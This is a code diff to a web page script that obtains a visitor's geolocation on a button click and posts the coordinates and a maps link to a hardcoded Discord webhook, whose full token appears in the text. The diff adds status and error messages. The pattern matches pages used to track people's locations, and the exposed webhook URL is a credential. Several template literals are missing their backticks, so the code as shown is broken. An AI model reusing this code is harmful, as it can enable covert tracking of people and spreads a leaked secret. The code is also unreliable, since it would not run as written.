@@ -10,9 +10,16 @@
   <p id="status"></p>
 
   <script>
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1465817293845172461/UHIfD_rdnyKXnDbwEsMhxJO0LXcIb5luRws-Q9Lxo0wsnS_t0q-EziKxH8yntNVF7l3B";
+
     function sendLocation() {
-      document.getElementById("status").innerText =
-        "Waiting for permission...";
+      const status = document.getElementById("status");
+      status.innerText = "Step 1: Button clicked ✅";
+
+      if (!navigator.geolocation) {
+        status.innerText = "ERROR: Geolocation not supported";
+        return;
+      }
 
       navigator.geolocation.getCurrentPosition(
         async (pos) => {
@@ -20,21 +27,24 @@
           const lon = pos.coords.longitude;
           const maps = https://maps.google.com/?q=${lat},${lon};
 
-          await fetch("https://discord.com/api/webhooks/1465817293845172461/UHIfD_rdnyKXnDbwEsMhxJO0LXcIb5luRws-Q9Lxo0wsnS_t0q-EziKxH8yntNVF7l3B", {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-              content:
-                📍 Location received\n${maps}\nLat: ${lat}\nLon: ${lon}
-            })
-          });
+          status.innerText = Step 2: Got location ✅ (${lat}, ${lon});
 
-          document.getElementById("status").innerText =
-            "Location sent ✅";
+          try {
+            const res = await fetch(WEBHOOK_URL, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                content: 📍 Location received\n${maps}\nLat: ${lat}\nLon: ${lon}
+              })
+            });
+
+            status.innerText = Step 3: Sent to Discord ✅ (HTTP ${res.status});
+          } catch (e) {
+            status.innerText = "ERROR sending to Discord: " + e;
+          }
         },
-        () => {
-          document.getElementById("status").innerText =
-            "Location denied ❌";
+        (err) => {
+          status.innerText = "ERROR getting location: " + err.message;
         }
       );
     }
